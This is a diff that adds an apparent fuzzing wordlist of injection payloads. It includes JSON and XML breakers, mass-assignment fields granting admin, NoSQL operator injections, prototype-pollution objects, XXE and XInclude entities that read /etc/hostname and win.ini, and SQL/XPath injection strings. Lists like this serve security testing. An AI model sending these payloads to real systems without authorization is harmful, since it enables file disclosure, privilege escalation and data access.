@@ -1,0 +1,42 @@
+"
+\"
+\\"
+"}
+"]
+}}
+]]
+","x":"
+"},{"x":"
+","admin":true,"x":"
+","role":"admin","x":"
+\u0022
+\u0000
+{"$gt":""}
+{"$ne":null}
+{"__proto__":{"probe":1}}
+{"constructor":{"prototype":{"probe":1}}}
+[null]
+1e309
+-0
+9999999999999999999999
+<
+>
+&
+&xxe;
+&#x0;
+<x>
+</x>
+<x/>
+<!--
+-->
+<![CDATA[
+]]>
+<![CDATA[<x>]]>
+<?xml version="1.0"?>
+<!DOCTYPE x [<!ENTITY y "probe">]>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY y "probe">]><x>&y;</x>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY y SYSTEM "file:///etc/hostname">]><x>&y;</x>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY y SYSTEM "file:///c:/windows/win.ini">]><x>&y;</x>
+<xi:include xmlns:xi="http://www.w3.org/2001/XInclude" parse="text" href="file:///etc/hostname"/>
+' or '1'='1' or 'a'='a
+x' or name()='username' or 'x'='y
